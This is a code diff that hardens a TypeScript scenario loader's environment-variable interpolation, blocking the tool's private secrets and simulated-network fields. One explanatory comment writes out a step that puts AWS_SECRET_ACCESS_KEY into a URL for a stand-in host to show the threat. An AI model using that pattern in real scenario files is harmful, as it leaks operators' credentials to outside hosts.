@@ -1,10 +1,18 @@
 import * as fs from "node:fs";
 import * as path from "node:path";
 import { parse as parseYaml } from "yaml";
+import { isSecretCredential } from "./persona.js";
+import { getLogger } from "./logger.js";
+import { refusePrivateEnv } from "./private-env.js";
+import { scenarioProblems } from "./scenario-checks.js";
 import { ScenarioSchema, type Scenario } from "./types.js";
-import { isSecretCredentialName } from "./url-redaction.js";
 
-export function loadScenarios(dir: string): Map<string, Scenario> {
+/** Takes one sentence about something in a scenario file that is ignored; without it the sentence goes to the log. */
+export type OnScenarioWarning = (text: string) => void;
+
+const logWarning: OnScenarioWarning = (text) => getLogger("scenario").warn(text);
+
+export function loadScenarios(dir: string, onWarning: OnScenarioWarning = logWarning): Map<string, Scenario> {
   if (!fs.existsSync(dir)) {
     throw new Error(`Scenarios directory not found: ${dir}`);
   }
@@ -17,7 +25,7 @@ export function loadScenarios(dir: string): Map<string, Scenario> {
   const map = new Map<string, Scenario>();
   for (const file of files) {
     const fullPath = path.join(dir, file);
-    const scenario = loadScenarioFile(fullPath);
+    const scenario = loadScenarioFile(fullPath, onWarning);
     if (map.has(scenario.id)) {
       throw new Error(`Duplicate scenario id "${scenario.id}" in ${file}`);
     }
@@ -26,47 +34,65 @@ export function loadScenarios(dir: string): Map<string, Scenario> {
   return map;
 }
 
-export function loadScenarioFile(filePath: string): Scenario {
+export function loadScenarioFile(filePath: string, onWarning: OnScenarioWarning = logWarning): Scenario {
   const raw = fs.readFileSync(filePath, "utf-8");
   const parsed = parseYaml(raw) as unknown;
+  refuseSimulationIn(parsed, filePath);
   const result = ScenarioSchema.safeParse(parsed);
-  if (!result.success) {
-    throw new Error(
-      `Invalid scenario ${path.basename(filePath)}:\n${result.error.issues
-        .map((e) => `  - ${e.path.join(".")}: ${e.message}`)
-        .join("\n")}`,
-    );
+  const { errors, warnings } = scenarioProblems(parsed);
+  if (!result.success || errors.length > 0) {
+    const schemaErrors = result.error?.issues.map((e) => `${e.path.join(".")}: ${e.message}`) ?? [];
+    throw new Error(`Invalid scenario ${path.basename(filePath)}:\n${[...schemaErrors, ...errors].map((e) => `  - ${e}`).join("\n")}`);
   }
+  refusePrivateEnvIn(result.data, filePath);
+  for (const text of warnings) onWarning(`${path.basename(filePath)}: ${text}`);
+  placeHandlers(result.data, path.dirname(path.resolve(filePath)));
   return result.data;
 }
 
-/**
- * Substitute placeholders in a string.
- *
- * Supported forms:
- *   ${persona.field}        — persona property by path
- *   ${env.VAR_NAME}         — process.env lookup
- *   ${stripe.card_number}   — Stripe test card values from env
- *   ${store.key}            — values stashed by previous steps (e.g. temp_inbox_address)
- */
+/** A `custom` step names its file as seen from the scenario file. A name that is no file there is left as it is: it can be a package or a URL. */
+function placeHandlers(scenario: Scenario, folder: string): void {
+  for (const step of scenario.steps ?? []) {
+    if (step.type !== "custom" || path.isAbsolute(step.handler)) continue;
+    const file = path.resolve(folder, step.handler);
+    if (/^\.{1,2}[/\\]/.test(step.handler) || fs.existsSync(file)) step.handler = file;
+  }
+}
+
+/** A report is about the real site: a scenario cannot simulate the network, as `see` and `act` can. */
+function refuseSimulationIn(scenario: unknown, filePath: string): void {
+  if (typeof scenario !== "object" || scenario === null) return;
+  const field = ["mocks", "offline"].find((name) => name in scenario);
+  if (field === undefined) return;
+  throw new Error(`Invalid scenario ${path.basename(filePath)}: \`${field}\` is not for scenarios; their reports are about the real site.`);
+}
+
+/** Refuse a scenario file that names a private variable before anything runs or is spent. */
+function refusePrivateEnvIn(scenario: Scenario, filePath: string): void {
+  try {
+    for (const m of JSON.stringify(scenario).matchAll(/\$\{env\.([\w.]+)\}/g)) refusePrivateEnv(m[1]!);
+  } catch (err) {
+    throw new Error(`Invalid scenario ${path.basename(filePath)}: ${(err as Error).message}`, { cause: err });
+  }
+}
+
 /**
  * Every environment variable a scenario has interpolated, in load order.
  *
- * `${env.X}` resolves against the whole of `process.env` with no allowlist, so
- * a scenario can read any variable the process can and place it in a URL, an
- * `act` instruction, or a `computer_use` task. Verified: a step declaring
- * `visit: https://example.test/?k=${env.AWS_SECRET_ACCESS_KEY}` sends the value
- * to whatever host the scenario names.
+ * `${env.X}` reads any variable the process has except PixelCheck's own
+ * secrets (see private-env.ts), and can place it in a URL, an `act`
+ * instruction or a `computer_use` task. A step declaring
+ * `visit: https://example.test/?k=${env.AWS_SECRET_ACCESS_KEY}` sends the
+ * value to whatever host the scenario names.
  *
  * That is a reasonable capability for a file the operator wrote. It is not
- * reasonable for one they copied — from a team repository, a template, an
- * example bundle — which is exactly what scenario files are.
- *
- * Narrowing what `${env.*}` can reach would break existing scenarios, so this
- * does not do that. It records which variables were read so the operator can
- * see it, and so their values can be added to the redaction patterns: only nine
- * specific keys are auto-redacted today, and AWS_SECRET_ACCESS_KEY,
- * GITHUB_TOKEN and DATABASE_URL are not among them.
+ * reasonable for one they copied, from a team repository, a template or an
+ * example bundle, which is what scenario files often are. Which of the
+ * operator's own variables a scenario needs cannot be told from here, so
+ * those are read, and recorded: the operator can see which, and their
+ * values are added to the redaction patterns. Only a few names are redacted
+ * without that, and AWS_SECRET_ACCESS_KEY, GITHUB_TOKEN and DATABASE_URL
+ * are not among them.
  */
 const interpolatedEnvKeys = new Set<string>();
 
@@ -80,7 +106,16 @@ export function _resetInterpolatedEnvKeysForTests(): void {
   interpolatedEnvKeys.clear();
 }
 
-
+/**
+ * Substitute placeholders in a string.
+ *
+ * Supported forms:
+ *   ${persona.field}        — persona property by path
+ *   ${env.VAR_NAME}         — process.env lookup; throws for one of
+ *                             PixelCheck's own secrets
+ *   ${stripe.card_number}   — Stripe test card values from env
+ *   ${store.key}            — values stashed by previous steps (e.g. temp_inbox_address)
+ */
 export function substituteTemplate(
   input: string,
   context: {
@@ -110,6 +145,7 @@ export function substituteTemplate(
       }
       if (root === "env" && context.env) {
           const key = rest.join(".");
+          refusePrivateEnv(key);
           const value = context.env[key];
           // Only record a hit: an unresolved `${env.X}` is left literal and
           // nothing leaves the process, so recording it would be noise.
@@ -133,7 +169,7 @@ export function substituteTemplate(
  * A step's text for a model, filled as `substituteTemplate` fills it except
  * that no secret is written into it. Each `${env.X}` that is set becomes the
  * placeholder `%X%`, and each `${persona.test_credentials.name}` that is
- * secret (every one but an account name; see `isSecretCredentialName`) becomes
+ * secret (as its file says, else every one but an account name) becomes
  * `%persona.test_credentials.name%`; the values go in `variables` under those
  * names. The browser agent puts a placeholder's value into what it types
  * without the model seeing it; a model that only reads the text gets the
@@ -156,6 +192,7 @@ export function substituteTemplateForModel(
     const [root, ...rest] = expr.split(".");
     if (root === "env" && context.env) {
       const key = rest.join(".");
+      refusePrivateEnv(key);
       const value = context.env[key];
       if (value === undefined) return match;
       interpolatedEnvKeys.add(key);
@@ -168,7 +205,7 @@ export function substituteTemplateForModel(
         credentials &&
         typeof credentials === "object" &&
         Object.prototype.hasOwnProperty.call(credentials, name) &&
-        isSecretCredentialName(name)
+        isSecretCredential(context.persona, name)
       ) {
         return placeholder(expr, String((credentials as Record<string, unknown>)[name]));
       }
